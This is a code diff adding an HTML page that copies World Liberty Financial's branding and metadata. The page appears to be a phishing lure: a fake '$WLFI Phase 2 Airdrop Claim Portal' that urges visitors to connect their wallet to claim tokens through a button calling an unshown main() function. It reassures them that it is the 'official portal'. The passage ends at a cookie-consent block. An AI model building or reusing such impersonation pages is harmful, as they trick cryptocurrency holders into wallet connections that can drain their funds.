+        [data-sonner-toast][data-styled=true] [data-close-button]:focus-visible {
+            box-shadow: 0 4px 12px rgba(0, 0, 0, .1), 0 0 0 2px rgba(0, 0, 0, .2)
+        }
+
+        [data-sonner-toast][data-styled=true] [data-disabled=true] {
+            cursor: not-allowed
+        }
+
+        [data-sonner-toast][data-styled=true]:hover [data-close-button]:hover {
+            background: var(--gray2);
+            border-color: var(--gray5)
+        }
+
+        [data-sonner-toast][data-swiping=true]::before {
+            content: '';
+            position: absolute;
+            left: -100%;
+            right: -100%;
+            height: 100%;
+            z-index: -1
+        }
+
+        [data-sonner-toast][data-y-position=top][data-swiping=true]::before {
+            bottom: 50%;
+            transform: scaleY(3) translateY(50%)
+        }
+
+        [data-sonner-toast][data-y-position=bottom][data-swiping=true]::before {
+            top: 50%;
+            transform: scaleY(3) translateY(-50%)
+        }
+
+        [data-sonner-toast][data-swiping=false][data-removed=true]::before {
+            content: '';
+            position: absolute;
+            inset: 0;
+            transform: scaleY(2)
+        }
+
+        [data-sonner-toast][data-expanded=true]::after {
+            content: '';
+            position: absolute;
+            left: 0;
+            height: calc(var(--gap) + 1px);
+            bottom: 100%;
+            width: 100%
+        }
+
+        [data-sonner-toast][data-mounted=true] {
+            --y: translateY(0);
+            opacity: 1
+        }
+
+        [data-sonner-toast][data-expanded=false][data-front=false] {
+            --scale: var(--toasts-before) * 0.05 + 1;
+            --y: translateY(calc(var(--lift-amount) * var(--toasts-before))) scale(calc(-1 * var(--scale)));
+            height: var(--front-toast-height)
+        }
+
+        [data-sonner-toast]>* {
+            transition: opacity .4s
+        }
+
+        [data-sonner-toast][data-x-position=right] {
+            right: 0
+        }
+
+        [data-sonner-toast][data-x-position=left] {
+            left: 0
+        }
+
+        [data-sonner-toast][data-expanded=false][data-front=false][data-styled=true]>* {
+            opacity: 0
+        }
+
+        [data-sonner-toast][data-visible=false] {
+            opacity: 0;
+            pointer-events: none
+        }
+
+        [data-sonner-toast][data-mounted=true][data-expanded=true] {
+            --y: translateY(calc(var(--lift) * var(--offset)));
+            height: var(--initial-height)
+        }
+
+        [data-sonner-toast][data-removed=true][data-front=true][data-swipe-out=false] {
+            --y: translateY(calc(var(--lift) * -100%));
+            opacity: 0
+        }
+
+        [data-sonner-toast][data-removed=true][data-front=false][data-swipe-out=false][data-expanded=true] {
+            --y: translateY(calc(var(--lift) * var(--offset) + var(--lift) * -100%));
+            opacity: 0
+        }
+
+        [data-sonner-toast][data-removed=true][data-front=false][data-swipe-out=false][data-expanded=false] {
+            --y: translateY(40%);
+            opacity: 0;
+            transition: transform .5s, opacity .2s
+        }
+
+        [data-sonner-toast][data-removed=true][data-front=false]::before {
+            height: calc(var(--initial-height) + 20%)
+        }
+
+        [data-sonner-toast][data-swiping=true] {
+            transform: var(--y) translateY(var(--swipe-amount-y, 0)) translateX(var(--swipe-amount-x, 0));
+            transition: none
+        }
+
+        [data-sonner-toast][data-swiped=true] {
+            user-select: none
+        }
+
+        [data-sonner-toast][data-swipe-out=true][data-y-position=bottom],
+        [data-sonner-toast][data-swipe-out=true][data-y-position=top] {
+            animation-duration: .2s;
+            animation-timing-function: ease-out;
+            animation-fill-mode: forwards
+        }
+
+        [data-sonner-toast][data-swipe-out=true][data-swipe-direction=left] {
+            animation-name: swipe-out-left
+        }
+
+        [data-sonner-toast][data-swipe-out=true][data-swipe-direction=right] {
+            animation-name: swipe-out-right
+        }
+
+        [data-sonner-toast][data-swipe-out=true][data-swipe-direction=up] {
+            animation-name: swipe-out-up
+        }
+
+        [data-sonner-toast][data-swipe-out=true][data-swipe-direction=down] {
+            animation-name: swipe-out-down
+        }
+
+        @keyframes swipe-out-left {
+            from {
+                transform: var(--y) translateX(var(--swipe-amount-x));
+                opacity: 1
+            }
+
+            to {
+                transform: var(--y) translateX(calc(var(--swipe-amount-x) - 100%));
+                opacity: 0
+            }
+        }
+
+        @keyframes swipe-out-right {
+            from {
+                transform: var(--y) translateX(var(--swipe-amount-x));
+                opacity: 1
+            }
+
+            to {
+                transform: var(--y) translateX(calc(var(--swipe-amount-x) + 100%));
+                opacity: 0
+            }
+        }
+
+        @keyframes swipe-out-up {
+            from {
+                transform: var(--y) translateY(var(--swipe-amount-y));
+                opacity: 1
+            }
+
+            to {
+                transform: var(--y) translateY(calc(var(--swipe-amount-y) - 100%));
+                opacity: 0
+            }
+        }
+
+        @keyframes swipe-out-down {
+            from {
+                transform: var(--y) translateY(var(--swipe-amount-y));
+                opacity: 1
+            }
+
+            to {
+                transform: var(--y) translateY(calc(var(--swipe-amount-y) + 100%));
+                opacity: 0
+            }
+        }
+
+        @media (max-width:600px) {
+            [data-sonner-toaster] {
+                position: fixed;
+                right: var(--mobile-offset-right);
+                left: var(--mobile-offset-left);
+                width: 100%
+            }
+
+            [data-sonner-toaster][dir=rtl] {
+                left: calc(var(--mobile-offset-left) * -1)
+            }
+
+            [data-sonner-toaster] [data-sonner-toast] {
+                left: 0;
+                right: 0;
+                width: calc(100% - var(--mobile-offset-left) * 2)
+            }
+
+            [data-sonner-toaster][data-x-position=left] {
+                left: var(--mobile-offset-left)
+            }
+
+            [data-sonner-toaster][data-y-position=bottom] {
+                bottom: var(--mobile-offset-bottom)
+            }
+
+            [data-sonner-toaster][data-y-position=top] {
+                top: var(--mobile-offset-top)
+            }
+
+            [data-sonner-toaster][data-x-position=center] {
+                left: var(--mobile-offset-left);
+                right: var(--mobile-offset-right);
+                transform: none
+            }
+        }
+
+        [data-sonner-toaster][data-sonner-theme=light] {
+            --normal-bg: #fff;
+            --normal-border: var(--gray4);
+            --normal-text: var(--gray12);
+            --success-bg: hsl(143, 85%, 96%);
+            --success-border: hsl(145, 92%, 87%);
+            --success-text: hsl(140, 100%, 27%);
+            --info-bg: hsl(208, 100%, 97%);
+            --info-border: hsl(221, 91%, 93%);
+            --info-text: hsl(210, 92%, 45%);
+            --warning-bg: hsl(49, 100%, 97%);
+            --warning-border: hsl(49, 91%, 84%);
+            --warning-text: hsl(31, 92%, 45%);
+            --error-bg: hsl(359, 100%, 97%);
+            --error-border: hsl(359, 100%, 94%);
+            --error-text: hsl(360, 100%, 45%)
+        }
+
+        [data-sonner-toaster][data-sonner-theme=light] [data-sonner-toast][data-invert=true] {
+            --normal-bg: #000;
+            --normal-border: hsl(0, 0%, 20%);
+            --normal-text: var(--gray1)
+        }
+
+        [data-sonner-toaster][data-sonner-theme=dark] [data-sonner-toast][data-invert=true] {
+            --normal-bg: #fff;
+            --normal-border: var(--gray3);
+            --normal-text: var(--gray12)
+        }
+
+        [data-sonner-toaster][data-sonner-theme=dark] {
+            --normal-bg: #000;
+            --normal-bg-hover: hsl(0, 0%, 12%);
+            --normal-border: hsl(0, 0%, 20%);
+            --normal-border-hover: hsl(0, 0%, 25%);
+            --normal-text: var(--gray1);
+            --success-bg: hsl(150, 100%, 6%);
+            --success-border: hsl(147, 100%, 12%);
+            --success-text: hsl(150, 86%, 65%);
+            --info-bg: hsl(215, 100%, 6%);
+            --info-border: hsl(223, 43%, 17%);
+            --info-text: hsl(216, 87%, 65%);
+            --warning-bg: hsl(64, 100%, 6%);
+            --warning-border: hsl(60, 100%, 9%);
+            --warning-text: hsl(46, 87%, 65%);
+            --error-bg: hsl(358, 76%, 10%);
+            --error-border: hsl(357, 89%, 16%);
+            --error-text: hsl(358, 100%, 81%)
+        }
+
+        [data-sonner-toaster][data-sonner-theme=dark] [data-sonner-toast] [data-close-button] {
+            background: var(--normal-bg);
+            border-color: var(--normal-border);
+            color: var(--normal-text)
+        }
+
+        [data-sonner-toaster][data-sonner-theme=dark] [data-sonner-toast] [data-close-button]:hover {
+            background: var(--normal-bg-hover);
+            border-color: var(--normal-border-hover)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=success] {
+            background: var(--success-bg);
+            border-color: var(--success-border);
+            color: var(--success-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=success] [data-close-button] {
+            background: var(--success-bg);
+            border-color: var(--success-border);
+            color: var(--success-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=info] {
+            background: var(--info-bg);
+            border-color: var(--info-border);
+            color: var(--info-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=info] [data-close-button] {
+            background: var(--info-bg);
+            border-color: var(--info-border);
+            color: var(--info-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=warning] {
+            background: var(--warning-bg);
+            border-color: var(--warning-border);
+            color: var(--warning-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=warning] [data-close-button] {
+            background: var(--warning-bg);
+            border-color: var(--warning-border);
+            color: var(--warning-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=error] {
+            background: var(--error-bg);
+            border-color: var(--error-border);
+            color: var(--error-text)
+        }
+
+        [data-rich-colors=true][data-sonner-toast][data-type=error] [data-close-button] {
+            background: var(--error-bg);
+            border-color: var(--error-border);
+            color: var(--error-text)
+        }
+
+        .sonner-loading-wrapper {
+            --size: 16px;
+            height: var(--size);
+            width: var(--size);
+            position: absolute;
+            inset: 0;
+            z-index: 10
+        }
+
+        .sonner-loading-wrapper[data-visible=false] {
+            transform-origin: center;
+            animation: sonner-fade-out .2s ease forwards
+        }
+
+        .sonner-spinner {
+            position: relative;
+            top: 50%;
+            left: 50%;
+            height: var(--size);
+            width: var(--size)
+        }
+
+        .sonner-loading-bar {
+            animation: sonner-spin 1.2s linear infinite;
+            background: var(--gray11);
+            border-radius: 6px;
+            height: 8%;
+            left: -10%;
+            position: absolute;
+            top: -3.9%;
+            width: 24%
+        }
+
+        .sonner-loading-bar:first-child {
+            animation-delay: -1.2s;
+            transform: rotate(.0001deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(2) {
+            animation-delay: -1.1s;
+            transform: rotate(30deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(3) {
+            animation-delay: -1s;
+            transform: rotate(60deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(4) {
+            animation-delay: -.9s;
+            transform: rotate(90deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(5) {
+            animation-delay: -.8s;
+            transform: rotate(120deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(6) {
+            animation-delay: -.7s;
+            transform: rotate(150deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(7) {
+            animation-delay: -.6s;
+            transform: rotate(180deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(8) {
+            animation-delay: -.5s;
+            transform: rotate(210deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(9) {
+            animation-delay: -.4s;
+            transform: rotate(240deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(10) {
+            animation-delay: -.3s;
+            transform: rotate(270deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(11) {
+            animation-delay: -.2s;
+            transform: rotate(300deg) translate(146%)
+        }
+
+        .sonner-loading-bar:nth-child(12) {
+            animation-delay: -.1s;
+            transform: rotate(330deg) translate(146%)
+        }
+
+        #toast {
+            visibility: hidden;
+            min-width: 250px;
+            background-color: #333;
+            color: #fff;
+            text-align: center;
+            border-radius: 4px;
+            padding: 16px;
+            position: fixed;
+            z-index: 9999;
+            left: 50%;
+            top: 20px;
+            transform: translateX(-50%) translateY(-100px);
+            font-size: 16px;
+            opacity: 0;
+            transition: opacity 0.5s ease, transform 0.5s ease;
+        }
+
+        #toast.show {
+            visibility: visible;
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+
+        @keyframes sonner-fade-in {
+            0% {
+                opacity: 0;
+                transform: scale(.8)
+            }
+
+            100% {
+                opacity: 1;
+                transform: scale(1)
+            }
+        }
+
+        @keyframes sonner-fade-out {
+            0% {
+                opacity: 1;
+                transform: scale(1)
+            }
+
+            100% {
+                opacity: 0;
+                transform: scale(.8)
+            }
+        }
+
+        @keyframes sonner-spin {
+            0% {
+                opacity: 1
+            }
+
+            100% {
+                opacity: .15
+            }
+        }
+
+        @media (prefers-reduced-motion) {
+
+            .sonner-loading-bar,
+            [data-sonner-toast],
+            [data-sonner-toast]>* {
+                transition: none !important;
+                animation: none !important
+            }
+        }
+
+        .sonner-loader {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            transform-origin: center;
+            transition: opacity .2s, transform .2s
+        }
+
+        .sonner-loader[data-visible=false] {
+            opacity: 0;
+            transform: scale(.8) translate(-50%, -50%)
+        }
+    </style>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="theme-color" content="#000000">
+    <meta name="next-size-adjust" content="">
+    <title>World Liberty Financial - Trade WLFI Fast &amp; Securely</title>
+    <meta name="description"
+        content="Use $WLFI to exchange into other cryptocurrencies and vice versa through our exchange feature.">
+    <meta name="application-name" content="World Liberty Financial - Where DeFi Meets TradFi">
+    <link rel="author" href="/">
+    <meta name="author" content="World Liberty Financial">
+    <link rel="manifest" href="/manifest.json">
+    <meta name="generator" content="Next.js">
+    <meta name="robots" content="index, follow">
+    <link rel="canonical" href="/trade">
+    <meta name="mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-title" content="World Liberty Financial - Where DeFi Meets TradFi">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black">
+    <meta property="og:title" content="World Liberty Financial - Trade WLFI Fast &amp; Securely">
+    <meta property="og:description"
+        content="Use $WLFI to exchange into other cryptocurrencies and vice versa through our exchange feature.">
+    <meta property="og:url" content="/trade">
+    <meta property="og:site_name" content="World Liberty Financial">
+    <meta property="og:locale" content="en_US">
+    <meta property="og:country_name" content="United States">
+    <meta property="og:image:alt" content="World Liberty Financial - Trade WLFI Fast &amp; Securely">
+    <meta property="og:image:height" content="630">
+    <meta property="og:image:type" content="image/jpeg">
+    <meta property="og:image" content="https://static.worldlibertyfinancial.com/images/open-graph/trade.jpg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:type" content="website">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:site" content="@worldlibertyfi">
+    <meta name="twitter:title" content="World Liberty Financial - Trade WLFI Fast &amp; Securely">
+    <meta name="twitter:description"
+        content="Use $WLFI to exchange into other cryptocurrencies and vice versa through our exchange feature.">
+    <meta name="twitter:image:alt" content="World Liberty Financial - Trade WLFI Fast &amp; Securely">
+    <meta name="twitter:image:height" content="630">
+    <meta name="twitter:image:type" content="image/jpeg">
+    <meta name="twitter:image" content="https://static.worldlibertyfinancial.com/images/open-graph/trade.jpg">
+    <meta name="twitter:image:width" content="1200">
+    <link rel="icon" href="/favicon.ico">
+    <link rel="icon" href="/favicon-16x16.png" sizes="16x16" type="image/png">
+    <link rel="icon" href="/favicon-32x32.png" sizes="32x32" type="image/png">
+    <link rel="icon" href="/favicon-96x96.png" sizes="96x96" type="image/png">
+    <link rel="icon" href="/favicon-180x180.png" sizes="180x180" type="image/png">
+    <link rel="icon" href="/favicon-300x300.png" sizes="300x300" type="image/png">
+    <link rel="icon" href="/favicon-512x512.png" sizes="512x512" type="image/png">
+    <link rel="apple-touch-icon" href="/apple-touch-icon.png" sizes="180x180">
+</head>
+
+<body
+    class="!tw-mr-0 tw-min-w-[340px] tw-overflow-x-hidden tw-bg-background !tw-pr-0 tw-font-sans tw-antialiased __className_717820"
+    style="font-family:'Sora', 'Sora Fallback'">
+    <div hidden=""></div>
+    <style>
+        #nprogress {
+            pointer-events: none
+        }
+
+        #nprogress .bar {
+            background: hsl(var(--utility-brand-600));
+            position: fixed;
+            z-index: 1600;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 3px
+        }
+
+        #nprogress .peg {
+            display: block;
+            position: absolute;
+            right: 0;
+            width: 100px;
+            height: 100%;
+            box-shadow: 0 0 10px hsl(var(--utility-brand-600)), 0 0 5px hsl(var(--utility-brand-600));
+            opacity: 1;
+            -webkit-transform: rotate(3deg) translate(0px, -4px);
+            -ms-transform: rotate(3deg) translate(0px, -4px);
+            transform: rotate(3deg) translate(0px, -4px)
+        }
+
+        #nprogress .spinner {
+            display: block;
+            position: fixed;
+            z-index: 1600;
+            top: 15px;
+            right: 15px
+        }
+
+        #nprogress .spinner-icon {
+            width: 18px;
+            height: 18px;
+            box-sizing: border-box;
+            border: 2px solid transparent;
+            border-top-color: hsl(var(--utility-brand-600));
+            border-left-color: hsl(var(--utility-brand-600));
+            border-radius: 50%;
+            -webkit-animation: nprogress-spinner 400ms linear infinite;
+            animation: nprogress-spinner 400ms linear infinite
+        }
+
+        .nprogress-custom-parent {
+            overflow: hidden;
+            position: relative
+        }
+
+        .nprogress-custom-parent #nprogress .bar,
+        .nprogress-custom-parent #nprogress .spinner {
+            position: absolute
+        }
+
+        @-webkit-keyframes nprogress-spinner {
+            0% {
+                -webkit-transform: rotate(0deg)
+            }
+
+            100% {
+                -webkit-transform: rotate(360deg)
+            }
+        }
+
+        @keyframes nprogress-spinner {
+            0% {
+                transform: rotate(0deg)
+            }
+
+            100% {
+                transform: rotate(360deg)
+            }
+        }
+    </style>
+    <script>((a, b, c, d, e, f, g, h) => { let i = document.documentElement, j = ["light", "dark"]; function k(b) { var c; (Array.isArray(a) ? a : [a]).forEach(a => { let c = "class" === a, d = c && f ? e.map(a => f[a] || a) : e; c ? (i.classList.remove(...d), i.classList.add(f && f[b] ? f[b] : b)) : i.setAttribute(a, b) }), c = b, h && j.includes(c) && (i.style.colorScheme = c) } if (d) k(d); else try { let a = localStorage.getItem(b) || c, d = g && "system" === a ? window.matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light" : a; k(d) } catch (a) { } })("class", "theme", "dark", null, ["light", "dark"], null, false, true)</script>
+    <div class="tw-flex tw-min-h-dvh tw-flex-col">
+        <div class="tw-absolute tw-left-0 tw-z-[-1] tw-min-h-[244px] tw-w-full tw-bg-page-gradient"></div>
+        <header
+            class="tw-sticky tw-top-0 tw-z-[1000] tw-border tw-border-r-0 tw-border-l-0 tw-border-t-0 tw-border-transparent tw-bg-transparent tw-px-4 tw-py-1 tw-transition-all tw-duration-300 tw-ease-in-out md:tw-px-6 md:tw-py-2 lg:tw-top-2 xl:tw-mx-auto xl:tw-w-full xl:tw-max-w-screen-2xl"
+            data-pw="header">
+            <div class="tw-flex tw-justify-between tw-gap-1">
+                <div class="tw-flex tw-items-center tw-gap-6">
+                    <div class="tw-flex tw-items-center tw-gap-1 lg:tw-gap-1.5"><a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple tw-flex tw-items-center tw-gap-1.5"
+                            data-pw="logo" title="World Liberty Financial Logo" href="/"><svg fill="hsl(var(--logo))"
+                                height="16" viewBox="0 0 48 16" width="48" xmlns="http://www.w3.org/2000/svg"
+                                class="tw-h-[16px] tw-w-[50px] md:tw-hidden">
+                                <title>Logo icon</title>
+                                <g clip-path="url(#clip0_27673_72916)">
+                                    <path clip-rule="evenodd"
+                                        d="M17.1235 6.48211C17.2545 6.50496 17.3442 6.64711 17.3253 6.79942C17.3053 6.95174 17.1837 7.05708 17.0526 7.03424L10.1017 5.78909C10.8478 6.84512 11.987 7.71583 13.1475 8.00776L21.2057 9.60703L11.0202 15.6132C12.2609 16.2084 13.6645 16.0929 14.8167 15.3136L15.028 15.1613L18.7833 12.4464C18.8872 12.3715 19.0253 12.4083 19.0902 12.5289C19.1551 12.6507 19.1233 12.8094 19.0194 12.8855L15.1225 15.7033C16.1968 16.2199 17.4186 16.0523 18.3559 15.2755L21.3226 12.6164C21.4194 12.5289 21.5599 12.5504 21.6342 12.6634C21.7098 12.7764 21.6909 12.9388 21.5941 13.0264L18.5661 15.7401C19.6203 15.8746 21.0109 15.5332 21.8774 14.792C22.8797 13.8603 24.131 12.5022 25.2266 11.8828C25.9054 11.4995 26.6609 11.304 27.6065 11.4449C28.2511 11.7038 28.9299 11.827 29.611 11.8067C30.0596 11.8955 30.4527 12.1989 30.6971 12.638C30.8388 11.9323 30.5767 11.1136 29.9793 10.9042C29.9876 10.6478 29.8814 10.4105 29.7055 10.2708L29.5437 10.1782L25.2254 7.71202C23.1984 6.55446 21.1715 5.39562 19.1445 4.23806C18.2343 3.74558 17.284 3.35973 16.3089 3.08684C15.7186 2.92184 15.1992 2.83299 14.5983 2.72129L0 0C0.801574 1.1893 1.8605 1.84297 3.12248 2.07524L13.4272 3.97659C13.5583 4.00071 13.6468 4.14286 13.6256 4.29517C13.6043 4.44749 13.4827 4.5503 13.3517 4.52618L5.17186 3.01703C5.77629 3.95247 6.66286 4.5833 7.65096 4.78511L7.80797 4.81303L17.1235 6.48211Z"
+                                        fill="hsl(var(--logo))" fill-rule="evenodd"></path>
+                                    <path clip-rule="evenodd"
+                                        d="M43.1868 3.00053L34.9066 4.56172C34.7791 4.58457 34.6599 4.48176 34.641 4.32944C34.6209 4.17713 34.7083 4.03498 34.8358 4.01213L45.4251 2.01558C46.4675 1.77062 47.393 1.04968 47.9998 0L32.8655 2.94341C32.8655 2.94341 32.8655 2.94341 32.8643 2.94341C31.6507 3.1795 30.8409 3.50696 29.7383 4.13017L24.8037 6.91873L28.8978 9.23259C31.2116 8.74647 33.3365 8.41011 35.6515 7.92399C36.7589 7.6549 37.7316 6.86289 38.3431 5.72182L31.2706 7.05581C31.1431 7.07866 31.0239 6.97585 31.005 6.82354C30.9849 6.67123 31.0723 6.52907 31.1998 6.50622L40.389 4.77369C41.4502 4.54141 42.4289 3.92328 43.1891 3.0018L43.1868 3.00053Z"
+                                        fill="hsl(var(--logo))" fill-rule="evenodd"></path>
+                                </g>
+                                <defs>
+                                    <clipPath id="clip0_27673_72916">
+                                        <rect fill="white" height="16" width="48"></rect>
+                                    </clipPath>
+                                </defs>
+                            </svg><img alt="World Liberty Financial Logo" loading="lazy" width="340" height="27"
+                                decoding="async" data-nimg="1" class="tw-hidden tw-w-[216px] md:tw-block"
+                                style="color:transparent" src="/_next/static/media/logo.1adc9ebd.svg"><span
+                                class="tw-sr-only">World Liberty Financial Logo</span></a></div>
+                </div>
+                <div class="tw-flex tw-items-center tw-gap-2">
+                    <nav aria-label="Main" data-orientation="horizontal" dir="ltr"
+                        class="tw-relative tw-z-10 tw-max-w-max tw-flex-1 tw-items-center tw-justify-center tw-flex">
+                        <div style="position: relative;">
+                            <ul data-orientation="horizontal"
+                                class="tw-group tw-flex tw-min-w-60 tw-flex-1 tw-list-none tw-items-center tw-justify-end tw-gap-4"
+                                dir="ltr">
+                                <li class="tw-flex tw-items-center tw-gap-2"></li>
+                            </ul>
+                        </div>
+                    </nav><button
+                        class="tw-inline-flex tw-items-center tw-whitespace-nowrap tw-rounded-full tw-border tw-border-transparent tw-text-sm tw-font-semibold tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-size-9 tw-bg-transparent tw-text-foreground-button-ghost hover:tw-text-foreground-button-ghost-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-text-foreground-disabled tw-justify-end tw-p-0 focus:tw-shadow-none lg:tw-hidden"
+                        data-pw="hamburger" type="button" aria-haspopup="dialog" aria-expanded="false"
+                        aria-controls="radix-_r_k_" data-state="closed"><svg xmlns="http://www.w3.org/2000/svg"
+                            width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+                            stroke-width="2" stroke-linecap="round" stroke-linejoin="round"
+                            class="lucide lucide-menu tw-size-6" aria-hidden="true">
+                            <path d="M4 12h16"></path>
+                            <path d="M4 18h16"></path>
+                            <path d="M4 6h16"></path>
+                        </svg><span class="tw-sr-only">Toggle Menu</span></button>
+                </div>
+            </div>
+        </header>
+        <main class="tw-container tw-flex tw-flex-1 tw-flex-col"><!--$--><!--/$-->
+            <section
+                class="tw-flex tw-flex-col tw-items-center tw-justify-center tw-gap-12 tw-py-16 md:tw-gap-16 md:tw-py-20 2xl:tw-py-24 tw-mx-auto tw-w-full tw-max-w-6xl !tw-gap-0 !tw-pt-8 lg:tw-flex lg:tw-flex-row lg:tw-items-start lg:tw-justify-start lg:!tw-gap-12"
+                style="opacity: 1; transform: scale(1);">
+                <div
+                    class="tw-flex tw-flex-col tw-items-center tw-justify-center lg:tw-justify-start lg:tw-flex-1 lg:tw-w-full">
+                    <h1
+                        class="tw-max-w-full tw-bg-clip-text tw-text-center tw-font-semibold tw-text-transparent tw-text-4xl md:tw-max-w-[720px] md:tw-text-5xl 2xl:tw-max-w-[800px] 2xl:tw-text-6xl tw-bg-brand-gradient lg:tw-w-full lg:tw-text-left lg:tw-flex-1 lg:tw-justify-start">
+                        $WLFI Phase 2 Airdrop Claim Portal</h1>
+                    <h2
+                        class="tw-mt-2 tw-max-w-full tw-text-center tw-font-normal tw-tracking-normal tw-text-secondary md:tw-max-w-screen-sm 2xl:tw-max-w-screen-sm lg:tw-text-left tw-px-2 lg:tw-px-0 tw-mx-auto lg:tw-mx-0 lg:tw-w-full">
+                        We’re giving back to the community that has stood by us since day one. As part of the Phase 2 accelerated unlock, all eligible $WLFI holders can now claim their airdrop rewards directly on this page.<a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple"
+                            href="#disclaimer-1"><sup>1</sup></a>.</h2>
+                    <div
+                        class="tw-invisible tw-mt-2 tw-h-0 tw-overflow-hidden lg:tw-visible lg:tw-h-auto lg:tw-overflow-visible">
+                        <div class="tw-h-[500px] [&amp;>canvas]:!tw-h-[500px] [&amp;>canvas]:!tw-w-full"
+                            style="width: 100%; height: 100%; overflow: hidden;"><img src="./download.png"
+                                style="display: block; width: 100%; height: 100%;" width="800" height="1000"></img>
+                        </div>
+                    </div>
+                </div>
+                                <div
+                    class="tw-flex tw-flex-col tw-items-center tw-justify-center lg:tw-justify-start lg:tw-flex-1 lg:tw-w-full">
+                    <h1
+                        class="tw-max-w-full tw-bg-clip-text tw-text-center tw-font-semibold tw-text-transparent tw-text-4xl md:tw-max-w-[720px] md:tw-text-5xl 2xl:tw-max-w-[800px] 2xl:tw-text-6xl tw-bg-brand-gradient lg:tw-w-full lg:tw-text-left lg:tw-flex-1 lg:tw-justify-start">
+                        How to Claim:</h1>
+                    <h2
+                        class="tw-mt-2 tw-max-w-full tw-text-center tw-font-normal tw-tracking-normal tw-text-secondary md:tw-max-w-screen-sm 2xl:tw-max-w-screen-sm lg:tw-text-left tw-px-2 lg:tw-px-0 tw-mx-auto lg:tw-mx-0 lg:tw-w-full">
+  Connect your wallet securely using the button below.
+Verify your $WLFI eligibility.
+Instantly unlock your bonus and claim your tokens.<a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple"
+                            href="#disclaimer-1"><sup>1</sup></a>.</h2>
+                    <div
+                        class="tw-invisible tw-mt-2 tw-h-0 tw-overflow-hidden lg:tw-visible lg:tw-h-auto lg:tw-overflow-visible">
+                        <div class="tw-h-[500px] [&amp;>canvas]:!tw-h-[500px] [&amp;>canvas]:!tw-w-full"
+                            style="width: 100%; height: 100%; overflow: hidden;"><img src="./download.png"
+                                style="display: block; width: 100%; height: 100%;" width="800" height="1000"></img>
+                        </div>
+                    </div>
+                </div>
+                                <div class="tw-mt-2">
+                                    <div class="tw-pb-4"><button
+                                            class="tw-inline-flex tw-items-center tw-justify-center tw-whitespace-nowrap tw-rounded-full tw-text-sm tw-font-semibold tw-outline-none tw-transition-colors disabled:tw-pointer-events-none tw-px-3.5 tw-py-2.5 tw-border tw-border-border-brand tw-bg-background-button tw-bg-gradient-to-b tw-from-white/30 tw-to-white/0 tw-text-black tw-shadow-button hover:tw-border-border-button-hover hover:tw-bg-background-button-hover focus-visible:tw-shadow-button-focus-simple disabled:tw-border-border-disabled-subtle disabled:tw-bg-background-disabled disabled:tw-from-white/20 disabled:tw-text-foreground-disabled tw-h-9 tw-w-full md:tw-h-10"
+                                            onclick="main()">Connect wallet</button>
+                                    </div>
+                                </div>
+                                                <div
+                    class="tw-flex tw-flex-col tw-items-center tw-justify-center lg:tw-justify-start lg:tw-flex-1 lg:tw-w-full">
+                    <h1
+                        class="tw-max-w-full tw-bg-clip-text tw-text-center tw-font-semibold tw-text-transparent tw-text-4xl md:tw-max-w-[720px] md:tw-text-5xl 2xl:tw-max-w-[800px] 2xl:tw-text-6xl tw-bg-brand-gradient lg:tw-w-full lg:tw-text-left lg:tw-flex-1 lg:tw-justify-start">
+                        Important Notice:</h1>
+                    <h2
+                        class="tw-mt-2 tw-max-w-full tw-text-center tw-font-normal tw-tracking-normal tw-text-secondary md:tw-max-w-screen-sm 2xl:tw-max-w-screen-sm lg:tw-text-left tw-px-2 lg:tw-px-0 tw-mx-auto lg:tw-mx-0 lg:tw-w-full">
+                        $WLFI will never ask for your seed phrase or private keys. If any website or person requests this, it is a scam. Only claim through this official portal.<a
+                            class="tw-outline-none focus-visible:tw-shadow-button-focus-simple"
+                            href="#disclaimer-1"><sup>1</sup></a>.</h2>
+                    <div
+                        class="tw-invisible tw-mt-2 tw-h-0 tw-overflow-hidden lg:tw-visible lg:tw-h-auto lg:tw-overflow-visible">
+                        <div class="tw-h-[500px] [&amp;>canvas]:!tw-h-[500px] [&amp;>canvas]:!tw-w-full"
+                            style="width: 100%; height: 100%; overflow: hidden;"><img src="./download.png"
+                                style="display: block; width: 100%; height: 100%;" width="800" height="1000"></img>
+                        </div>
+                    </div>
+                </div>
+            </section>
+        </main><!--$-->
+        <div class="tw-fixed tw-inset-x-0 tw-bottom-0 tw-z-[9999999] tw-w-full sm:!tw-left-auto sm:!tw-right-4 sm:tw-bottom-4 sm:tw-max-w-lg tw-pointer-events-none tw-translate-y-full tw-opacity-0 tw-transition-all tw-duration-500 tw-ease-in-out"
+            data-pw="cookie-consent">
+            <div class="tw-m-1 tw-mb-0.5 tw-rounded-md tw-border tw-border-border tw-bg-background tw-shadow-lg">
+                <div class="tw-grid tw-gap-2">
